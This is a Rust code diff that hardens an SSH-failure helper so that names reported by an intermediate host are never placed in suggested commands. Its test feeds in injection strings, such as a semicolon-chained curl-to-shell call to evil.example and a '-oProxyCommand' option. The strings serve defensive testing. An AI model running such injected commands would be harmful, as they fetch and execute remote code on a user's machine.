@@ -115,7 +115,12 @@ pub(super) fn ssh_reason(stderr: &str) -> Option<String> {
     } else {
         ""
     };
-    Some(format!("{}{suffix}", &reason[..end]))
+    let mut shown: String = reason[..end]
+        .chars()
+        .filter(|character| !super::hidden(*character))
+        .collect();
+    shown.push_str(suffix);
+    Some(shown)
 }
 
 /// How SSH names the greeting that comes before any login.
@@ -150,14 +155,21 @@ const HOST_KEY_REFUSED: &str = "Host key verification failed";
 const HOST_KEY_CHANGED: &str = "its host key is not the one this computer knows";
 const HOP_KEY_CHANGED: &str = "a host key is not the one this computer knows";
 
-/// The login SSH's `reason` says was refused, such as `me@studio`.
+/// The login SSH's `reason` says was refused, such as `me@studio`. A computer
+/// on the way can print a line that reads the same, so it is never made part
+/// of a command.
 fn refused_login(reason: &str) -> Option<&str> {
     let (login, _) = reason.split_once(": Permission denied (")?;
-    (login.contains('@')
+    (login.contains('@') && !login.contains(char::is_whitespace)).then_some(login)
+}
+
+/// Whether `login` is fit to be quoted in a message.
+fn plain_login(login: &str) -> bool {
+    login.len() <= 80
+        && !login.starts_with('-')
         && login
-            .chars()
-            .all(|c| !c.is_whitespace() && !c.is_control() && c != '`'))
-    .then_some(login)
+            .bytes()
+            .all(|byte| byte.is_ascii_alphanumeric() || b"._@:-".contains(&byte))
 }
 
 /// What to do about SSH's `reason` for not connecting to `host`. cagents
@@ -185,34 +197,38 @@ fn remedy(reason: &str, host: &str, agent: bool) -> String {
             ("that device's host key", "the device's own")
         };
         format!(
-            "This computer hasn't accepted {whose} yet. Run `ssh {host}` in a terminal, compare the fingerprint it shows with {own}, and answer yes only if they match. Then try again."
+            "This computer hasn't accepted {whose} yet. Run `ssh {host}` in a terminal, compare the fingerprint it shows with {own}, read there or over a connection you already trust, and answer yes only if they match. Then try again."
         )
     } else if let Some((_, methods)) = reason.split_once("Permission denied") {
-        // A jump host's refusal is settled with that computer, by the name
-        // SSH gives it.
-        let (it, asked, named) = match refused_login(reason).filter(|_| on_the_way) {
-            Some(login) => (
-                format!("{login}, a computer the connection goes through,"),
-                login,
-                " (or the name your SSH settings give it)",
-            ),
-            None => ("It".to_owned(), host, ""),
+        // A jump host's refusal is settled with that computer.
+        let it = if !on_the_way {
+            "It".to_owned()
+        } else if let Some(login) = refused_login(reason).filter(|login| plain_login(login)) {
+            format!("“{login}”, a computer the connection goes through,")
+        } else {
+            "A computer the connection goes through".to_owned()
         };
         let unlock = if agent {
             "If the key has a passphrase, unlock it with `ssh-add`.".to_owned()
         } else {
             format!(
-                "If the key has a passphrase or is kept in an SSH agent, cagents may not be able to use it: it was started without an agent (SSH_AUTH_SOCK isn't set). Close cagents, then start it with `cagents ui` from a terminal where `ssh {host}` connects without asking anything."
+                "If the key has a passphrase or is kept in an SSH agent, cagents may not be able to use it: it was started without an agent (SSH_AUTH_SOCK isn't set). Start it from a terminal where `ssh {host}` connects without asking anything; for the app, close it first, then run `cagents ui` there."
             )
         };
         // SSH lists the ways it would have let this computer in.
         if methods.contains("password") || methods.contains("keyboard-interactive") {
+            let copy = if on_the_way {
+                "Use `ssh-copy-id` in a terminal, with the name your SSH settings give that computer,"
+                    .to_owned()
+            } else {
+                format!("Run `ssh-copy-id {host}` in a terminal")
+            };
             format!(
-                "{it} wanted a password, which can't be asked for here. Run `ssh-copy-id {asked}`{named} in a terminal to sign in with a key instead, after `ssh-keygen` if you have no key. {unlock} Then try again."
+                "{it} wanted a password, which can't be asked for here. {copy} to sign in with a key instead, after `ssh-keygen` if you have no key. {unlock} Then try again."
             )
         } else {
             format!(
-                "{it} didn't accept this computer's key. {unlock} Check that `ssh {asked}`{named} connects without asking anything, then try again."
+                "{it} didn't accept this computer's key. {unlock} Check that `ssh {host}` connects without asking anything, then try again."
             )
         }
     } else {
@@ -396,12 +412,18 @@ mod tests {
             )
         };
         let password = remedy("me@jump: Permission denied (publickey,password).\r\n");
-        assert!(password.starts_with("me@jump, a computer the connection goes through, wanted"));
-        assert!(password.contains("`ssh-copy-id me@jump`"), "{password}");
-        assert!(!password.contains("studio"), "{password}");
+        assert!(
+            password.starts_with("“me@jump”, a computer the connection goes through, wanted"),
+            "{password}"
+        );
+        assert!(
+            password.contains("`ssh-copy-id`") && !password.contains("studio"),
+            "{password}"
+        );
         let key = remedy("me@jump: Permission denied (publickey).\r\n");
         assert!(
-            key.contains("`ssh me@jump`") && !key.contains("studio"),
+            key.starts_with("“me@jump”, a computer the connection goes through, didn't")
+                && key.contains("`ssh studio`"),
             "{key}"
         );
         // Connecting to the device asks about the jump host's key.
@@ -415,6 +437,37 @@ mod tests {
             "Host key for jump has changed and you have requested strict checking.\r\nHost key verification failed.\r\n",
         );
         assert!(!changed.contains("answer yes"), "{changed}");
+    }
+
+    /// What a computer on the way calls itself is never in a command, and is
+    /// quoted only when it is plain.
+    #[test]
+    fn a_name_from_the_connection_is_never_in_a_command() {
+        let settled = |login: &str| {
+            let stderr = format!(
+                "{login}: Permission denied (password).\r\nConnection closed by UNKNOWN port 65535\r\n"
+            );
+            remedy(&ssh_reason(&stderr).unwrap(), "studio", true)
+        };
+        for login in [
+            "x@y;curl${IFS}evil.example|sh",
+            "-oProxyCommand=x@y",
+            "x@`y`",
+            "x@y”",
+        ] {
+            let settled = settled(login);
+            assert!(
+                settled.starts_with("A computer the connection goes through wanted"),
+                "{settled}"
+            );
+            assert!(!settled.contains(login), "{settled}");
+        }
+        // A character that turns text around isn't shown at all.
+        assert!(settled("x@\u{202e}y").starts_with("“x@y”, a computer"));
+        let plain = settled("me@jump.example");
+        for command in plain.split('`').skip(1).step_by(2) {
+            assert!(!command.contains("jump"), "{plain}");
+        }
     }
 
     #[test]
